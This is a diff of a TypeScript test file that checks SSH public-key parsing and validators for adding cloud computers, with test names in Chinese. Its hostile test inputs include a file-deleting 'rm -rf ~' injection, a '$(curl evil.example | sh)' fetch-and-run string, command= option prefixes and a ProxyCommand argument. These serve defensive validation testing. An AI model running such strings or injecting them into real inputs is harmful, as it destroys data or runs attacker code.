@@ -3,7 +3,11 @@ import { generateKeyPairSync } from "node:crypto";
 import { describe, it } from "node:test";
 import {
   parsePublicKey,
+  isCanonicalPublicKey,
   isCloudAddWorkspaceArgs,
+  isCloudAuthorizeKeyArgs,
+  isCloudHostKeyScanArgs,
+  isCloudHostKeyTrustArgs,
   isCloudAdoptArgs,
   isCloudComputerDraft,
   isCloudListDirsArgs,
@@ -134,7 +138,7 @@ describe("公钥校验（搭建引导：队友贴来的、本机读到的都走�
     }
   });
 
-  it("注释里有引号、$()、反引号、分号、弯引号、控制字符：整段注释丢掉，密钥照用，拼出的一行只剩安全字符", () => {
+  it("注释里有引号、$()、反引号、分号、弯引号：整段注释丢掉，密钥照用，拼出的一行只剩安全字符", () => {
     const hostile = [
       "'; rm -rf ~; echo '",
       "$(curl evil.example | sh)",
@@ -146,8 +150,6 @@ describe("公钥校验（搭建引导：队友贴来的、本机读到的都走�
       "back\\slash",
       "${HOME}",
       "tab\tinside && touch x",
-      "nul\u0000byte",
-      "bell\u0007",
       "a".repeat(101),
     ];
     for (const comment of hostile) {
@@ -207,6 +209,14 @@ describe("公钥校验（搭建引导：队友贴来的、本机读到的都走�
     }
   });
 
+  it("夹着控制字符（NUL、响铃、ESC、DEL、C1）：整行拒，不只是丢注释（2026-12-21 起）", () => {
+    for (const text of [`${ed} nul\u0000byte`, `${ed} bell\u0007`, `${ed} \u001b[31mred`, `${ed} del\u007f`, `${ed} c1\u0085x`, `ssh-ed25519\u0000${ed.slice(11)}`]) {
+      deepStrictEqual(parsePublicKey(text), { ok: false, problem: "control-char" }, JSON.stringify(text));
+    }
+    // 字段之间的制表符照旧可以
+    strictEqual(parsePublicKey(`${ed}\talex@laptop`).ok, true);
+  });
+
   it("空、过长", () => {
     deepStrictEqual(parsePublicKey("  \n "), { ok: false, problem: "empty" });
     deepStrictEqual(parsePublicKey(`ssh-rsa ${"A".repeat(20000)}`), { ok: false, problem: "too-long" });
@@ -219,6 +229,25 @@ describe("公钥校验（搭建引导：队友贴来的、本机读到的都走�
       strictEqual(parsed.ok, true, text);
       if (parsed.ok) strictEqual(SAFE_LINE.test(parsed.line), true, parsed.line);
     }
+  });
+});
+
+describe("一条路添加云电脑的入参（2026-12-21）", () => {
+  const ed = realEd25519();
+  it("邀请同事：公钥必须是规范的一行；选项前缀、私钥、多行、控制字符、多余空白、丢了注释的都拒", () => {
+    strictEqual(isCloudAuthorizeKeyArgs({ computerId: "gpubox", key: ed }), true);
+    strictEqual(isCloudAuthorizeKeyArgs({ computerId: "gpubox", key: `${ed} sam@laptop` }), true);
+    for (const key of [`no-pty ${ed}`, `command="id" ${ed}`, "-----BEGIN OPENSSH PRIVATE KEY-----", `${ed}\n${ed}`, `${ed} a\u0007`, ` ${ed}`, `${ed}  sam@laptop`, `${ed} it's`, "", 42]) {
+      strictEqual(isCloudAuthorizeKeyArgs({ computerId: "gpubox", key }), false, JSON.stringify(key));
+    }
+    strictEqual(isCloudAuthorizeKeyArgs({ computerId: "../x", key: ed }), false);
+    strictEqual(isCanonicalPublicKey(ed), true);
+  });
+  it("主机指纹：读要合法的 SSH 目标，确认只认 32 位十六进制的 token", () => {
+    strictEqual(isCloudHostKeyScanArgs({ ssh: "dev@gpubox" }), true);
+    strictEqual(isCloudHostKeyScanArgs({ ssh: "-oProxyCommand=x" }), false);
+    strictEqual(isCloudHostKeyTrustArgs({ token: "0123456789abcdef0123456789abcdef" }), true);
+    for (const token of ["", "xyz", "0123456789ABCDEF0123456789ABCDEF", 1]) strictEqual(isCloudHostKeyTrustArgs({ token }), false, String(token));
   });
 });
 
